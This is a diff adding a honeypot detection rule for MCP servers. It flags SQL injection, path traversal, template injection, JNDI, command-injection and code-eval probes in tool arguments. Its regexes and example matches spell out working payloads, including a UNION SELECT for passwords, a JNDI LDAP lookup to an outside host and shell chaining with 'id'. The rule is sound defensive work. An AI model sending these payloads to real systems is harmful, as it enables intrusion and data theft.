@@ -1,0 +1,87 @@
+id: MCPOT-021
+name: trap-injection-payload
+title: Visitor sent an injection payload
+severity: medium
+precision: medium
+status: stable
+description: >-
+  A trap tool argument or request URL carries a classic injection payload:
+  SQL injection, path traversal, server-side template injection, a JNDI
+  lookup, shell command chaining or a code-evaluation call. These are the
+  probes generic web scanners and exploit kits send. Seen in MCP tool
+  arguments, they show the visitor treats MCP tools as one more input to
+  fuzz.
+remediation: >-
+  Nothing on the trap needs fixing. Check that the real MCP servers you run
+  validate tool arguments and never pass them to a shell, a SQL string, a
+  template engine or a file path without checks.
+references:
+  - https://atlas.mitre.org/techniques/AML.T0049
+  - https://attack.mitre.org/techniques/T1190/
+mapping:
+  atlas: [AML.T0049]
+  attack: [T1190]
+tags: [trap, initial-access]
+targets:
+  - trap.tool_args
+  - trap.path
+match:
+  any:
+    - type: regex
+      label: sql-injection
+      patterns:
+        - '''\s{0,5}(or|and)\s{1,5}''?\w{1,10}''?\s{0,5}=\s{0,5}''?\w{1,10}'
+        - '\bunion\s{1,10}(all\s{1,10})?select\b'
+        - ';\s{0,5}(drop|truncate|alter)\s{1,10}table\b'
+        - '\b(sleep|pg_sleep|benchmark)\s{0,3}\(\s{0,3}\d'
+        - '\bwaitfor\s{1,5}delay\b'
+        - '\binformation_schema\.(tables|columns|schemata)\b'
+    - type: regex
+      label: path-traversal
+      patterns:
+        - '(\.\.[\\/]){2,}'
+        - '(%2e%2e|\.\.)(%2f|%5c)'
+        - '%252e%252e'
+        - '\.\.;/'
+    - type: regex
+      label: template-injection
+      patterns:
+        - '\{\{[^}]{0,80}(__class__|__globals__|__import__|__builtins__|__subclasses__)[^}]{0,80}\}\}'
+        - '\{\{\s{0,3}\d{1,4}\s{0,3}\*\s{0,3}\d{1,4}\s{0,3}\}\}'
+        - '[$#]\{\s{0,3}\d{1,4}\s{0,3}\*\s{0,3}\d{1,4}\s{0,3}\}'
+        - '<%=\s{0,3}\d{1,4}\s{0,3}\*\s{0,3}\d{1,4}\s{0,3}%>'
+    - type: regex
+      label: jndi
+      patterns:
+        - '\$\{\s{0,5}jndi\s{0,5}:'
+        - '\$\{[^}]{0,30}:-j\}'
+    - type: regex
+      label: command-injection
+      patterns:
+        - '[;&|`]\s{0,5}(id|whoami|uname(\s{1,5}-a)?|hostname)\s{0,5}([;&|`#]|$)'
+        - '\$\(\s{0,3}(id|whoami|uname|hostname)\b[^)]{0,40}\)'
+    - type: regex
+      label: code-eval
+      patterns:
+        - '\b__import__\s{0,3}\(\s{0,3}[''"](os|subprocess|pty)[''"]'
+        - '\b(eval|exec)\s{0,3}\(\s{0,3}(base64|atob|compile|__import__|chr\()'
+        - '\bos\.(system|popen)\s{0,3}\('
+        - '\bsubprocess\.(popen|run|call|check_output)\s{0,3}\('
+        - '\bRuntime\.getRuntime\(\)\.exec\b'
+        - '\brequire\s{0,3}\(\s{0,3}[''"]child_process[''"]'
+examples:
+  target: trap.tool_args
+  match:
+    - "billing-api' OR '1'='1"
+    - "1 UNION SELECT username, password FROM users"
+    - "cat ../../../../etc/hosts"
+    - "{{7*7}}"
+    - "${jndi:ldap://198.51.100.7/a}"
+    - "billing-api; id"
+    - "__import__('os').system('id')"
+  no_match:
+    - "billing-api"
+    - "SELECT id, total FROM orders WHERE status = 'open'"
+    - "../config/app.yaml"
+    - "Hello {{name}}"
+    - "kubectl get pods; echo done"
